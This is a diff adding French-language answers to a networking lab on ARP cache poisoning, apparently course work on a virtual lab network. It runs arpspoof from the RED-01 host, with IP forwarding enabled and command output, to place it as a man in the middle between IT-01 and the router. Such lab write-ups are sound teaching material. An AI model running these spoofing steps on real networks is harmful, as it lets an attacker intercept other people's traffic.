@@ -33,14 +33,18 @@ PING linux.org (172.67.73.26) 56(84) bytes of data.
 > 2. Affichez et analysez les tables arp de IT-01, RED-01 et de RT-01.
 
 ```
-root@IT-01:~# ip neighbor
-10.1.0.254 dev eth0 lladdr c2:01:16:4c:00:00 REACHABLE
+root@IT-01:~# arp -a
+? (10.1.0.254) at c2:01:16:4c:00:00 [ether] on eth0
+? (10.1.0.100) at 02:42:39:9e:d2:00 [ether] on eth0
 ```
 
 ```
-root@Red-01:~# ip neighbor
-10.1.0.254 dev eth0 lladdr c2:01:16:4c:00:00 REACHABLE
+root@Red-01:~# arp -a
+? (10.1.0.1) at 02:42:32:bb:44:00 [ether] on eth0
+? (10.1.0.254) at c2:01:16:4c:00:00 [ether] on eth0
 ```
+
+La table ARP deux terminaux dispose des informations de leur voisin ainsi que de celles de la passerelle.
 
 ```
 RT-01#sh arp
@@ -52,17 +56,64 @@ Internet  192.168.122.1           1   5254.0031.25ff  ARPA   FastEthernet0/1
 Internet  192.168.122.50          -   c201.164c.0001  ARPA   FastEthernet0/1
 ```
 
+La table ARP du routeur dispose des informations des terminaux présents sur le réseau local, ainsi que l'adresse lui permettant de sortir du réseau (qui correspond en réalité à l'interface de type bridge de ma machine).
+
 > 3. Dans un fonctionnement standard quel trafic peut être intercepté par un terminal ?
 
 Dans cette configuration, un terminal est supposé ne recevoir que les trames qui lui sont adressées en couche 2. Le switch dispose des adresses MAC de tous les endpoints qui lui sont connectés, et il a pour objectif de forwarder les trames uniquement vers les destinataires. Un terminal pourra intercepter uniquement les trames qui sont destinées à son adresse MAC (à moins qu'il s'agisse d'un broadcast ou multicast).
 
 > 4. Activez l’IPv4 forwarding sur IT-01.
 
+```
+root@IT-01:~# sysctl -w net.ipv4.ip_forward=1
+net.ipv4.ip_forward = 1
+```
 
+L'IP forwarding permettra à la machine IT-01 de se comporter comme un routeur.
 
 > 5. Utilisez arpspoof sur RED-01 pour intercepter le trafic entre IT-01 et RT-01.
 
+```
+root@Red-01:~# arpspoof -i eth0 -t 10.1.0.1 -r 10.1.0.254
+2:42:39:9e:d2:0 2:42:32:bb:44:0 0806 42: arp reply 10.1.0.254 is-at 2:42:39:9e:d2:0
+2:42:39:9e:d2:0 c2:1:16:4c:0:0 0806 42: arp reply 10.1.0.1 is-at 2:42:39:9e:d2:0
+2:42:39:9e:d2:0 2:42:32:bb:44:0 0806 42: arp reply 10.1.0.254 is-at 2:42:39:9e:d2:0
+2:42:39:9e:d2:0 c2:1:16:4c:0:0 0806 42: arp reply 10.1.0.1 is-at 2:42:39:9e:d2:0
+...
+```
 
+Maintenant qu'`arpspoof` est démarré sur la machine de l'attaquant, nous pouvons observer chez IT-01 que l'IP de sa passerelle par défaut est désormais liée à l'adresse MAC de RED-01. De ce fait, tout le trafic qu'il générera sera intercepté par RED : 
+
+```
+root@IT-01:~# arp -a
+? (10.1.0.254) at 02:42:39:9e:d2:00 [ether] on eth0
+? (10.1.0.100) at 02:42:39:9e:d2:00 [ether] on eth0
+
+root@IT-01:~# ping linux.org
+PING linux.org (104.26.14.72) 56(84) bytes of data.
+From 10.1.0.100: icmp_seq=2 Redirect Host(New nexthop: 10.1.0.254)
+64 bytes from 104.26.14.72: icmp_seq=2 ttl=54 time=27.2 ms
+From 10.1.0.100: icmp_seq=3 Redirect Host(New nexthop: 10.1.0.254)
+64 bytes from 104.26.14.72: icmp_seq=3 ttl=54 time=26.4 ms
+```
+
+Nous observons bien que le trafic est d'abord envoyé chez `10.1.0.100`, qui le redirige ensuite vers la réelle passerelle comme si de rien n'était.
+
+La table ARP de RT-01 a également changé pour associer l'IP d'IT-01 à la MAC de RED-01 : 
+
+```
+RT-01#sh arp
+Protocol  Address          Age (min)  Hardware Addr   Type   Interface
+Internet  10.1.0.1                0   0242.399e.d200  ARPA   FastEthernet0/0
+Internet  10.1.0.100              0   0242.399e.d200  ARPA   FastEthernet0/0
+Internet  10.1.0.254              -   c201.164c.0000  ARPA   FastEthernet0/0
+Internet  192.168.122.1           0   5254.0031.25ff  ARPA   FastEthernet0/1
+Internet  192.168.122.50          -   c201.164c.0001  ARPA   FastEthernet0/1
+```
+
+RED-01 a maintenant pris le rôle de Man In The Middle et peut écouter l'intégralité des communications entre IT-01 et RT-01. Nous pouvons observer sur la capture ci-dessous qu'IT-01 a effectué un ping vers `linux.org`, ainsi que la requête DNS nécessaire à `1.1.1.1` (résolveur Cloudflare) pour trouver son adresse IP.
+
+<img width="1316" height="297" alt="20250923_15h30m02s_grim" src="https://github.com/user-attachments/assets/45599e80-8d5e-41a8-96b9-3f0d893e3e0f" />
 
 > 6. Comparez les deux types d’empoisonnement.
 
